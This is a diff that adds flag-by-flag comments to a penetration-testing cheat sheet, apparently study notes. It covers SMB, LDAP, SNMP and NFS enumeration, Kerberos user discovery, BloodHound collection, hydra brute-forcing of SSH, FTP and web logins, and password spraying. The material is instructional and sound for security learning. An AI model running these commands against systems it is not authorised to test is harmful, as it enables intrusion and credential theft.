@@ -1946,26 +1946,38 @@ Complete looting of shares, users and policy via SMB/RPC:
 ```bash
 # 1. netexec, null session, guest and signature/signing check
 #> First move with no credentials: lists shares and, with rid-brute, recovers the domain's users
+#- -u '' -p '' : empty credentials (null session); 'guest' tries the guest account
+#- --shares : lists the shares and access permissions
+#- --users --rid-brute : recovers users by cycling RIDs (even without a direct listing)
 netexec smb $IP -u '' -p '' --shares
 netexec smb $IP -u 'guest' -p '' --shares
 netexec smb $IP -u '' -p '' --users --rid-brute
 
 # 2. smbmap, read/write permissions on shares
 #> Shows at a glance where you have READ/WRITE: a writable share is often the way in
+#- -H $IP : target host; -u/-p user and password (null = anonymous session)
+#- -R : recursively lists the shares' content
+#- --depth 5 : maximum recursion depth
 smbmap -H $IP -u null -p ''
 smbmap -H $IP -u '$USER' -p '$PASS' -R --depth 5
 
 # 3. smbclient, anonymous access, listing and recursive extraction
 #> Download the whole content of readable shares in bulk: look for configs, backups and credentials in the files
+#- -L //$IP : lists the available shares
+#- -N : no password (anonymous access)
+#- -c 'recurse ON; prompt OFF; mget *' : batch commands — recursive, no confirmations, download everything
 smbclient -L //$IP -N
 smbclient //$IP/Shares -N -c 'recurse ON; prompt OFF; mget *'
 
 # 4. enum4linux-ng, all-in-one enumeration (users, groups, policy, shares)
 #> One single command gathering users, groups, password policy and shares: a full SMB overview
+#- -A : runs all checks (users, groups, shares, policy)
 enum4linux-ng -A $IP
 
 # 5. rpcclient, enumeration via null session
 #> Via MS-RPC (even anonymous) extract the domain's user and group lists, to use for spraying/roasting
+#- -U '' -N : empty user and no password (null session)
+#- -c '<command>' : runs an rpcclient command (enumdomusers/querydispinfo/enumdomgroups) and exits
 rpcclient -U '' -N $IP -c 'enumdomusers'
 rpcclient -U '' -N $IP -c 'querydispinfo'
 rpcclient -U '' -N $IP -c 'enumdomgroups'
@@ -1976,24 +1988,35 @@ Domain enumeration from a Linux attacker machine:
 ```bash
 # 1. Naming context and anonymous bind
 #> Gets the domain's base DN (e.g. DC=eh,DC=local), needed for every subsequent LDAP query
+#- -x : simple authentication (anonymous here)
+#- -H ldap://$IP : LDAP server URI
+#- -s base namingcontexts : reads only the root entry to get the naming contexts
 ldapsearch -x -H ldap://$IP -s base namingcontexts
 
 # 2. Full tree dump (anonymous or with credentials)
 #> Downloads the whole AD tree: users, groups and often passwords in the description/info fields
+#- -b "DC=...": base DN to start the search from
+#- -D '<user>' -w '<pass>' : authenticated bind with user and password
 ldapsearch -x -H ldap://$IP -b "DC=domain,DC=local"
 ldapsearch -x -H ldap://$IP -D '$USER@$DOMAIN' -w '$PASS' -b "DC=domain,DC=local"
 
 # 3. netexec LDAP, users, descriptions and passwords in description fields
 #> Lists users and, with get-desc-users, reads descriptions: it happens to find cleartext passwords there
+#- --users : lists the domain users
+#- -M get-desc-users : module that reads each user's description field
 netexec ldap $IP -u '$USER' -p '$PASS' --users
 netexec ldap $IP -u '$USER' -p '$PASS' -M get-desc-users
 
 # 4. Kerberos user enumeration without credentials (kerbrute)
 #> With no credentials at all, check which usernames exist in the domain by querying Kerberos (quiet)
+#- userenum : user-enumeration mode; -d domain; --dc the Domain Controller IP
+#- <wordlist> : list of usernames to try against Kerberos
 kerbrute userenum -d $DOMAIN --dc $IP /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
 
 # 5. BloodHound ingestion from Linux (rusthound-ce / bloodhound-python)
 #> Collects the domain graph to load into BloodHound: so you find the shortest path to Domain Admin
+#- rusthound-ce -i $IP -d $DOMAIN -z : Rust collector; -z zips the output
+#- bloodhound-python -ns $IP -c all --zip : -ns the DNS/DC, -c all collects everything, --zip compresses
 rusthound-ce -i $IP -u '$USER' -p '$PASS' -d $DOMAIN -z
 bloodhound-python -u '$USER' -p '$PASS' -d $DOMAIN -ns $IP -c all --zip
 ```
@@ -2003,14 +2026,19 @@ Extracting system information via SNMP (UDP 161):
 ```bash
 # 1. Brute force the community string
 #> The community string is like an SNMP password: guess it (often 'public') to unlock every query
+#- onesixtyone -c <file> : tries the community strings in the file against the host
 onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt $IP
 
 # 2. Full MIB tree walk (community 'public')
 #> Dumps everything SNMP exposes: processes with their arguments (sometimes passwords), users, software, network
+#- -v2c : SNMP protocol version 2c
+#- -c public : community string used to authenticate
 snmpwalk -v2c -c public $IP
 
 # 3. Targeted extraction: processes, users, software, ports, commands
 #> Query only the useful branches: running process arguments often hide credentials
+#- <OID> : the specific MIB branch to query (users, running processes, etc.)
+#- snmpbulkwalk : like snmpwalk but uses bulk requests (faster on large trees)
 snmpwalk -v2c -c public $IP 1.3.6.1.4.1.77.1.2.25   # users
 snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.2  # running processes
 snmpbulkwalk -v2c -c public $IP
@@ -2021,14 +2049,18 @@ Mounting and escalation via exported NFS shares:
 ```bash
 # 1. List available exports
 #> Shows which folders the NFS server shares and under what restrictions: the starting point
+#- showmount -e $IP : shows the NFS server's export list (-e)
 showmount -e $IP
 
 # 2. Mount the share (without lock)
 #> Mount the share locally and browse it like a folder: look for SSH keys, backups and sensitive files
+#- mount -t nfs : mounts an NFS-type filesystem
+#- -o nolock : disables file locking (avoids issues if the lockd service doesn't respond)
 sudo mkdir -p /mnt/nfs && sudo mount -t nfs -o nolock $IP:/share /mnt/nfs
 
 # 3. Check for no_root_squash (see section 13.4 for the escalation)
 #> If the export has no_root_squash, your local root is also root on the share: opens up the privesc (see 13.4)
+#- cat /etc/exports : shows the export options (look for no_root_squash); ls -la the share permissions
 cat /etc/exports 2>/dev/null; ls -la /mnt/nfs
 ```
 
@@ -2037,22 +2069,32 @@ Password attacks on network services and web forms:
 ```bash
 # 1. SSH
 #> Brute force a known user's password over SSH: only use this once you already have a valid username
+#- -l $USER : single username (-L <file> for a list)
+#- -P <wordlist> : password list to try
+#- ssh://$IP : service and target
 hydra -l $USER -P /usr/share/wordlists/rockyou.txt ssh://$IP
 
 # 2. FTP
 #> Tries a list of users × passwords on FTP: useful if anonymous is closed but the service is exposed
+#- -L users.txt : list of usernames to try
+#- ftp://$IP : target FTP service
 hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ftp://$IP
 
 # 3. HTTP POST form (adapt parameters and the failure string)
 #> Brute forces a login form: the final string ("Invalid") tells hydra how to recognize a failure
+#- http-post-form "<path>:<body>:<fail>" : path, POST body (^USER^/^PASS^) and the failure string
 hydra -l admin -P /usr/share/wordlists/rockyou.txt $IP http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"
 
 # 4. HTTP Basic Auth
 #> Attacks the browser's Basic auth popup; `-f` stops at the first success
+#- -f : stops at the first valid login found
+#- http-get / : attacks Basic auth on the given path
 hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -f $IP http-get /
 
 # 5. SMB/WinRM password spraying (one password across many users)
 #> A single common password across every user: avoids the lockouts a classic brute force would cause
+#- -u users.txt -p 'Winter2024!' : tries the single password against each user in the file
+#- --continue-on-success : doesn't stop at the first success (finds every user with that password)
 netexec smb $IP -u users.txt -p 'Winter2024!' --continue-on-success
 ```
 
